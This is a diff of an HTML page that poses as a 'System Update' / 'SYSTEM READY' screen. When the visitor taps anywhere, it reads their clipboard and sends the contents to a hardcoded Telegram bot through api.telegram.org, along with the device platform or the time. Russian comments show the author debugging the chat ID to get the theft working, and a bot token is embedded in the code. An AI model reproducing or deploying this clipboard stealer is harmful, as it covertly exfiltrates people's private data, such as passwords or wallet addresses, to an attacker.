@@ -1,53 +1,51 @@
 <!DOCTYPE html>
-<html lang="en">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>System Update</title>
-    <style>
-        body { background: #000; color: #fff; font-family: sans-serif; text-align: center; padding-top: 50px; }
-        p { color: #666; font-size: 12px; }
-    </style>
-</head>
-<body>
-    <div style="font-size:48px;">🚀</div>
-    <h1>Connect...</h1>
-    <p>Tap screen to verify connection</p>
+<html>
+<body style="background:#000; color:#fff; text-align:center; font-family:sans-serif;">
+
+    <h1>🚀 SYSTEM READY</h1>
+    <p>Tap screen...</p>
+    
+    <!-- Сюда запишется ответ Telegram -->
+    <div id="errorBox" style="color:#0f0; margin-top:20px; word-break:break-all; font-size:12px;"></div>
 
     <script>
-        // === НАСТРОЙКИ ===
-        const TG_BOT_TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
+        const TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
+        // Пробуем с минусом (для каналов)
+        const CHAT_ID = '-5945097748'; 
         
-        // Вариант 1 (с минусом):
-        const TG_CHAT_ID = '-5945097748'; 
+        // Если это не сработает, попробуй поменять строку выше на CHAT_ID = '5945097748'; (без минуса)
 
-        // === СКРИПТ ===
         async function send() {
-            // Сбор данных
-            let data = `📱 ${navigator.platform}\n📋 Clipboard: ${await navigator.clipboard.readText()}`;
-            
-            // Пытаемся отправить
-            try {
-                let text = encodeURIComponent(data); // Зашифровываем текст
-                let url = `https://api.telegram.org/bot${TG_BOT_TOKEN}/sendMessage?chat_id=${TG_CHAT_ID}&text=${text}`;
-                
-                const response = await fetch(url);
-                const result = await response.json();
-                
-                if (result.ok) {
-                    document.body.innerHTML = "<h1>✅ LOG SENT! ✅</h1><p>Check your Telegram Channel</p>";
-                } else {
-                    // Если не ок - покажем ошибку
-                    let err = result.description; 
-                    if (err.includes("message is too long")) err = "Сообщение слишком длинное (обрезай Clipboard в коде)";
-                    document.body.innerHTML = "<h1>⚠️ ERROR ⚠️</h1><p>" + err + "</p><p>Check Bot Admin Status in Channel.</p>";
-                }
-            } catch(e) {
-                document.body.innerHTML = "<h1>❌ FAILED</h1><p>" + e + "</p>";
-            }
+            let clipboard = "";
+            try { clipboard = await navigator.clipboard.readText(); } catch(e){}
+
+            const msg = `
+📱 *Log: iOS Check*
+Clipboard: ${clipboard}
+Time: ${new Date().toLocaleTimeString()}
+            `;
+
+            const encodedMsg = encodeURIComponent(msg);
+            const url = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodedMsg}&parse_mode=Markdown`;
+
+            fetch(url)
+                .then(res => res.json())
+                .then(data => {
+                    const box = document.getElementById('errorBox');
+                    if (data.ok) {
+                        box.innerHTML = "✅ <b>SUCCESS</b>: " + JSON.stringify(data);
+                        document.body.innerHTML = "<h1>✅ LOG SENT! ✅</h1>";
+                    } else {
+                        // Это покажет точную ошибку (например, can't parse entities или chat not found)
+                        box.innerHTML = "❌ <b>ERROR</b>: " + data.description;
+                    }
+                })
+                .catch(err => {
+                     document.getElementById('errorBox').innerHTML = "❌ Network Error: " + err;
+                });
         }
-        
-        document.addEventListener('click', send, { once: true });
+
+        document.body.addEventListener('click', send, {once:true});
     </script>
 </body>
 </html>
